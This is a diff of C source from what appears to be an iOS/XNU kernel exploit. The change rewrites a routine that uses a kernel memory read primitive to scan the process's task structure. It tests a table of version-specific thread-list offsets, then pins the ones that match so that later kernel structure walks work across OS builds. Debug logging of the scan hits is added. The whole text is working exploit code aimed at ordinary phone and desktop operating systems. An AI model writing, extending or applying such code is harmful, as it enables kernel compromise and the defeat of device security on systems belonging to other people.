@@ -4926,54 +4926,69 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
     samples[0].hdr = samples[1].hdr = krw_thread_zone_hdr;
     samples[0].epp = samples[1].epp = krw_thread_zone_epp;
 
-    // Scan task struct for the threads queue_head: candidate offset
-    // whose (next, prev) stored values both canonicalize to
-    // element-aligned threads after subtracting the chain offset.
+    // Scan task struct for the threads queue_head over statically
+    // derived candidates: offTask in [0x40,0x400) x tt_next in a
+    // finite candidate set (legacy 0x418; xnu-main thread.h parses
+    // 0x380..0x3d0 by CONFIG variant; +808 machine_thread delta
+    // variants 0x6a8..0x6e0 for the 27.0 embedded-state layout).
+    // Alignment uses VA pageoff (== PA pageoff), no walk needed
+    // for filtering. Pure reads of the task page; no deref.
     uint64_t selfTask = task_self();
     uint32_t chosenOff = 0;
+    uint32_t chosenTT = off_thread_task_threads_next;
     int headCands = 0;
     uint32_t nearOff[4] = {0, 0, 0, 0};
     uint32_t nearIdx[4] = {0, 0, 0, 0};
     int nearCnt = 0;
-    uint64_t headElem = 0, tailElem = 0;
-    if (selfTask && krw_thread_zone_elemsize) {
-        uint32_t candOffs[129];
-        int nCandOff = 0;
-        if (off_task_threads_next >= 0x40 && off_task_threads_next < 0x400)
-            candOffs[nCandOff++] = off_task_threads_next;
-        for (uint32_t off = 0x40; off < 0x400; off += 8)
-            if (off != off_task_threads_next) candOffs[nCandOff++] = off;
-        for (int ci = 0; ci < nCandOff; ci++) {
-            uint32_t off = candOffs[ci];
-            uint64_t vN = kread64(selfTask + off);
-            uint64_t eN = vN ? rc_canonical_from_raw44(vN) : 0;
-            uint64_t candN = (eN > off_thread_task_threads_next) ? eN - off_thread_task_threads_next : 0;
-            if (!candN) continue;
-            uint64_t paN = 0;
-            if (!rc_pa_for_canon(candN, &paN)) continue;
-            uint64_t poN = paN & 0x3fffULL;
-            if (poN < krw_thread_zone_hdr ||
-                ((poN - krw_thread_zone_hdr) % krw_thread_zone_elemsize) != 0 ||
-                ((poN - krw_thread_zone_hdr) / krw_thread_zone_elemsize) >= krw_thread_zone_epp)
-                continue;
-            if (nearCnt < 4) {
-                nearOff[nearCnt] = off;
-                nearIdx[nearCnt] = (uint32_t)((poN - krw_thread_zone_hdr) / krw_thread_zone_elemsize);
-            }
-            nearCnt++;
-            uint64_t vP = kread64(selfTask + off + 8);
-            uint64_t eP = vP ? rc_canonical_from_raw44(vP) : 0;
-            uint64_t candP = (eP > off_thread_task_threads_next) ? eP - off_thread_task_threads_next : 0;
-            if (!candP || !rc_threads_elem_aligned(candP, NULL)) continue;
-            headCands++;
-            if (!chosenOff) {
-                chosenOff = off;
-                headElem = candN;
-                tailElem = candP;
-                samples[0].raw = vN;
-                samples[0].elemCanon = candN;
-                samples[1].raw = vP;
-                samples[1].elemCanon = candP;
+    uint32_t hitOff[8] = {0, 0, 0, 0, 0, 0, 0, 0};
+    uint32_t hitTT[8] = {0, 0, 0, 0, 0, 0, 0, 0};
+    uint32_t hitIN[8] = {0, 0, 0, 0, 0, 0, 0, 0};
+    uint32_t hitIP[8] = {0, 0, 0, 0, 0, 0, 0, 0};
+    int hitCnt = 0;
+    if (selfTask && krw_thread_zone_elemsize && krw_thread_zone_epp) {
+        static const uint32_t ttCands[18] = {
+            0x418, 0x380, 0x388, 0x398, 0x3a0, 0x3b0, 0x3b8, 0x3c0,
+            0x3c8, 0x3d0, 0x6a8, 0x6b0, 0x6b8, 0x6c0, 0x6c8, 0x6d0,
+            0x6d8, 0x6e0 };
+        uint64_t vals[121];
+        for (int i = 0; i < 121; i++)
+            vals[i] = kread64(selfTask + 0x40 + i * 8);
+        for (int ti = 0; ti < 18; ti++) {
+            uint32_t tt = ttCands[ti];
+            for (int oi = 0; oi < 120; oi++) {
+                uint32_t off = 0x40 + (uint32_t)oi * 8;
+                uint64_t vN = vals[oi], vP = vals[oi + 1];
+                uint64_t eN = vN ? rc_canonical_from_raw44(vN) : 0;
+                uint64_t candN = (eN > tt) ? eN - tt : 0;
+                if (!candN) continue;
+                uint64_t poN = candN & 0x3fffULL;
+                if (poN < krw_thread_zone_hdr) continue;
+                uint64_t relN = poN - krw_thread_zone_hdr;
+                if ((relN % krw_thread_zone_elemsize) != 0) continue;
+                uint32_t idxN = (uint32_t)(relN / krw_thread_zone_elemsize);
+                if (idxN >= krw_thread_zone_epp) continue;
+                if (nearCnt < 4) { nearOff[nearCnt] = off; nearIdx[nearCnt] = idxN; }
+                nearCnt++;
+                uint64_t eP = vP ? rc_canonical_from_raw44(vP) : 0;
+                uint64_t candP = (eP > tt) ? eP - tt : 0;
+                if (!candP) continue;
+                uint64_t poP = candP & 0x3fffULL;
+                if (poP < krw_thread_zone_hdr) continue;
+                uint64_t relP = poP - krw_thread_zone_hdr;
+                if ((relP % krw_thread_zone_elemsize) != 0) continue;
+                uint32_t idxP = (uint32_t)(relP / krw_thread_zone_elemsize);
+                if (idxP >= krw_thread_zone_epp) continue;
+                headCands++;
+                if (hitCnt < 8) {
+                    hitOff[hitCnt] = off; hitTT[hitCnt] = tt;
+                    hitIN[hitCnt] = idxN; hitIP[hitCnt] = idxP;
+                }
+                hitCnt++;
+                if (headCands == 1) {
+                    chosenOff = off; chosenTT = tt;
+                    samples[0].raw = vN; samples[0].elemCanon = candN;
+                    samples[1].raw = vP; samples[1].elemCanon = candP;
+                }
             }
         }
         if (headCands != 1) {
@@ -4985,9 +5000,13 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
             samples[0].elem = samples[1].elem = krw_thread_zone_elemsize;
             samples[0].hdr = samples[1].hdr = krw_thread_zone_hdr;
             samples[0].epp = samples[1].epp = krw_thread_zone_epp;
+        } else {
+            // Pin runtime offsets (single source for all walks).
+            off_task_threads_next = chosenOff;
+            off_thread_task_threads_next = chosenTT;
         }
     }
-    printf("[td] d1b headOff=%x cands=%d\n", chosenOff, headCands);
+    printf("[td] d1b headOff=%x cands=%d tt=%x\n", chosenOff, headCands, chosenTT);
     fflush(stdout);
     usleep(30000);
     printf("[td] d1c near=%d o0=%x/%u o1=%x/%u o2=%x/%u o3=%x/%u\n",
@@ -5226,6 +5245,10 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
                 fprintf(tf, "scanNear cnt=%d off0=%x/%u off1=%x/%u off2=%x/%u off3=%x/%u\n",
                         nearCnt, nearOff[0], nearIdx[0], nearOff[1], nearIdx[1],
                         nearOff[2], nearIdx[2], nearOff[3], nearIdx[3]);
+                fprintf(tf, "scanHits cnt=%d\n", hitCnt);
+                for (int hi = 0; hi < hitCnt && hi < 8; hi++)
+                    fprintf(tf, " hit off=%x tt=%x idxN=%u idxP=%u\n",
+                            hitOff[hi], hitTT[hi], hitIN[hi], hitIP[hi]);
                 for (int i = 0; i < 3; i++)
                     fprintf(tf, "sample %s raw=%llx want=%u plain=%d pa=%llx elemCanon=%llx\n",
                             samples[i].label, (unsigned long long)samples[i].raw,
